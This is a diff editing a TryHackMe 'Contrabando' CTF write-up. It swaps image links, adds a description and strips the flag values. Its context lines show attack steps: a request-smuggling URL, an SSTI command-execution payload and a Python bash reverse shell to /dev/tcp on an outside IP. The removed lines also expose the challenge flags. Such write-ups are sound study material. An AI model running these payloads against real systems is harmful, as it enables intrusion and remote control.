@@ -20,9 +20,9 @@ tags:
   - "Web"
   - "Linux"
 excerpt: "A Hard-rated TryHackMe machine featuring HTTP Request Smuggling (CVE-2023-25690) against Apache mod_proxy, command injection in a backend PHP script for container access, internal pivot via SSRF and SSTI in a host Flask app, bash glob pattern matching oracle in a sudo vault script, and Python 2 input() eval RCE to root."
-readTime: "20 min"
 rating: 4.8
 url: "https://asbawy.com/writeups/thm-contrabando"
+description: "TryHackMe Contrabando, step by step: HTTP request smuggling in Apache, SSRF and template injection to reach the host, then two sudo script bugs for root."
 ---
 
 import { Callout } from "@/components/Callout";
@@ -78,7 +78,7 @@ $ nmap -sT -T3 --top-ports 100 -oN nmap-top100.txt 10.112.158.140
 $ nmap -sT -T3 -sV -sC -p22,80 -oN nmap-versions.txt 10.112.158.140
 ```
 
-![Port scan results](https://i.imgur.com/Bc70abB.png)
+![Port scan results](/images/thm-contrabando/Bc70abB.webp)
 
 ```text
 PORT   STATE SERVICE VERSION
@@ -93,7 +93,7 @@ Only two ports. The SSH version (`8.2p1 Ubuntu` build for Ubuntu 20.04/focal) co
 
 The main page is a "COMING SOON" splash with a link to a beta page:
 
-![Web page discovery](https://i.imgur.com/FoERFfA.png)
+![Web page discovery](/images/thm-contrabando/FoERFfA.webp)
 
 Key observations from `curl`:
 
@@ -155,7 +155,7 @@ daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
 ...
 ```
 
-![File read via readfile](https://i.imgur.com/tW29O6d.png)
+![File read via readfile](/images/thm-contrabando/tW29O6d.webp)
 
 Reading `/etc/hosts` tells us we are inside a Docker container:
 
@@ -224,7 +224,7 @@ GET /page/test%20HTTP/1.1%0D%0AHost:%20localhost%0D%0A%0D%0APOST%20/gen.php%20HT
 Host: 10.112.158.140
 ```
 
-![Smuggled request + reverse shell](https://i.imgur.com/8opwNBj.png)
+![Smuggled request + reverse shell](/images/thm-contrabando/8opwNBj.webp)
 
 With a `netcat` listener running, we get a shell back:
 
@@ -248,7 +248,7 @@ We are `www-data` in a **Docker container** (`124a042cc76c`). The `Content-Lengt
 
 From inside the container we enumerate the Docker bridge network (`172.18.0.0/24`). The gateway `172.18.0.1` is the host machine - and it exposes an interesting port:
 
-![Internal network scan](https://i.imgur.com/stOW8v1.png)
+![Internal network scan](/images/thm-contrabando/stOW8v1.webp)
 
 ```bash
 www-data@124a042cc76c:/var/www/html$ for p in 22 80 443 5000 8000 8080 8888 9000; do
@@ -313,7 +313,7 @@ $ curl -s -X POST http://172.18.0.1:5000/ \
     </div>
 ```
 
-![SSTI proof](https://i.imgur.com/Ed2CQNe.png)
+![SSTI proof](/images/thm-contrabando/Ed2CQNe.webp)
 
 Now weaponize it into command execution:
 
@@ -331,7 +331,7 @@ Chain a few commands through the same SSTI primitive:
 {{request.application.__globals__.__builtins__.__import__('os').popen('id && hostname && ls -la /home/hansolo && cat /home/hansolo/hansolo_userflag.txt').read()}}
 ```
 
-![User flag](https://i.imgur.com/JX9u6qt.png)
+![User flag](/images/thm-contrabando/JX9u6qt.webp)
 
 ```text
 uid=1000(hansolo) gid=1000(hansolo) groups=1000(hansolo)
@@ -341,7 +341,7 @@ contrabando
 THM{FLAG}
 ```
 
-<SpoilerFlag label="User Flag" flag="THM{Th3_BeST_SmuGGl3R_In_Da_GalaXy}" />
+<SpoilerFlag label="User Flag" />
 
 ---
 
@@ -406,7 +406,7 @@ while true; do
 done
 ```
 
-![Password brute force](https://i.imgur.com/ViZ3Ypt.png)
+![Password brute force](/images/thm-contrabando/ViZ3Ypt.webp)
 
 ```text
 [+] Current password: E
@@ -438,7 +438,7 @@ User hansolo may run the following commands on contrabando:
     (root) /usr/bin/python* /opt/generator/app.py
 ```
 
-![sudo -l output](https://i.imgur.com/daCfltk.png)
+![sudo -l output](/images/thm-contrabando/daCfltk.webp)
 
 This confirms the second sudo rule: `(root) /usr/bin/python* /opt/generator/app.py`. While it requires a password, we now possess hansolo's password (`EQu5ehwHcRfZ`).
 
@@ -476,7 +476,7 @@ We automate the interaction with `pexpect` (SSH → sudo → feed length → inj
 payload = '__import__("subprocess").Popen("setsid bash -c \'bash -i >& /dev/tcp/192.168.139.59/5577 0>&1\'", shell=True).pid'
 ```
 
-![Root shell + root flag](https://i.imgur.com/iRzFDXR.png)
+![Root shell + root flag](/images/thm-contrabando/iRzFDXR.webp)
 
 ```text
 $ python3 sudo_rce.py
@@ -492,4 +492,4 @@ root@contrabando:/home/hansolo# cat /root/root.txt
 THM{FLAG}
 ```
 
-<SpoilerFlag label="Root Flag" flag="THM{All_AbouT_PassW0rds}" />
+<SpoilerFlag label="Root Flag" />
